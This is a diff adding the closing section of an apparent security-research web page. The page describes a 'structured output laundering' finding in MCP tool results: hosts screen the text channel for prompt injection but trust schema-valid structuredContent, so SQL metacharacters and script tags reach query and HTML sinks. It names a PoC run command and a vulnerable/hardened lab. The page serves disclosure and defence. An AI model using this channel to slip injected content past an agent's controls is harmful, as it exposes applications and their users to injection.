+    <li>MCP spec 2025-06-18 + <a href="https://modelcontextprotocol.io/seps/2106">SEP-2106</a> — clients SHOULD accept any JSON value in <code>structuredContent</code> and validate it against <code>outputSchema</code> if present; neither names the asymmetry as a vulnerability class.</li>
+  </ul>
+  <p>The general idea "validation isn't sanitisation" is prior art and is credited. The unfound part is the <em>channel asymmetry</em>: one result, two channels, and a host that applies its injection control to one and treats a schema-pass on the other as trust.</p>
+
+  <h3>Proof 2 — absent from a 540-entry coverage atlas</h3>
+  <p>A 540-prompt LLM threat-coverage atlas (mapped to OWASP/MITRE ATLAS/NIST, v2026.11.03) carries "treat tool outputs as untrusted data" and a full 31-entry MCP domain, but <strong>no</strong> entry for <code>structuredContent</code> / output-schema-trust. The generic rule is covered; the structured-channel laundering is not.</p>
+
+  <h3>Proof 3 — real-world test (PASS, confirmed in source)</h3>
+  <p>The channel asymmetry is a property of <code>langchain-mcp-adapters</code> shipping code, not just the lab: <code>response_format="content_and_artifact"</code> routes text to <code>ToolMessage.content</code> (model) and <code>structuredContent</code> to <code>ToolMessage.artifact</code> ("kept for application code only"). This is the step that makes the finding real rather than theoretical.</p>
+
+  <h3>Proof 4 — measured, reproducible delta</h3>
+  <p>The lab proof asserts on what reached each sink, not a return code: the SQL metacharacters and <code>&lt;script&gt;</code> land in the query and HTML under <code>vuln</code>, are bound/escaped under <code>hardened</code>, and the byte-identical text copy is quarantined in both. Run <code>python -m attacks.n4_structured_output_laundering</code>; the regression test pins both halves.</p>
+
+  <div class="callout note"><span class="lbl">Grade</span><p><span class="grade g-real">novel</span> · <span class="grade g-real">real-world: PASS</span>. Novel framing, confirmed in shipping code. The only link still owed is a deployed app shown sinking the artifact unsanitised — the last step, not the mechanism. Not a proven field 0-day; a confirmed, exploitable asymmetry in how real hosts route tool output.</p></div>
+</div></section>
+
+<footer><div class="wrap">
+  <p>The testbed runs offline and binds to loopback only. Every secret is a <code>LABCANARY-*</code> string. The finding ships a runnable PoC and a regression test pinning both halves — exploit under <code>vuln</code>, fix under <code>hardened</code>.</p>
+  <div class="disclaimer">
+    Authorized security research against a target I built; none of it run against anyone else's systems. The channel asymmetry is confirmed in the shipping source of <code>langchain-mcp-adapters</code>; the end-to-end sink exploitation is application-dependent and reported as such. Evidence grade: adapter source plus a langchain forum thread, SDK/spec text, and a prior-art sweep. Lab-confirmed, and — for the asymmetry — real-world-confirmed.
+  </div>
+</div></footer>
